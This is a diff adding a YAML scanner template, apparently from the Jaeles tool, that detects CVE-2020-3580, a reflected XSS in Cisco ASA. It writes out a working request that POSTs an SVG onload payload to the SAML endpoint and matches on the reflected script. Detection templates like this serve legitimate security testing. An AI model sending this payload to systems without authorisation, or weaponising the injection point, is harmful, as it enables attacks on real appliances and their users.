@@ -1,0 +1,33 @@
+id: jaeles-cisco-asa-post-xss
+name: Cisco ASA POST based XSS - CVE-2020-3580
+severity: low
+tags:
+- cves
+- cve
+- xss
+- jaeles
+references:
+- https://twitter.com/ptswarm/status/1408050644460650502/photo/1
+info:
+  imported-from: jaeles
+  cve-id: CVE-2020-3580
+requests:
+- method: POST
+  path:
+  - /+CSCOE+/saml/sp/acs?tgname=a
+  headers:
+    User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:55.0) Gecko/20100101 Firefox/55
+    Content-Type: application/x-www-form-urlencoded
+  body: SAMLResponse="><svg/onload=alert(1)>
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: dsl
+    dsl:
+    - (contains(header, "<svg/onload=alert(1)>") || contains(body, "<svg/onload=alert(1)>"))
+  - type: dsl
+    dsl:
+    - (contains(header, "tgcookieset") || contains(body, "tgcookieset"))
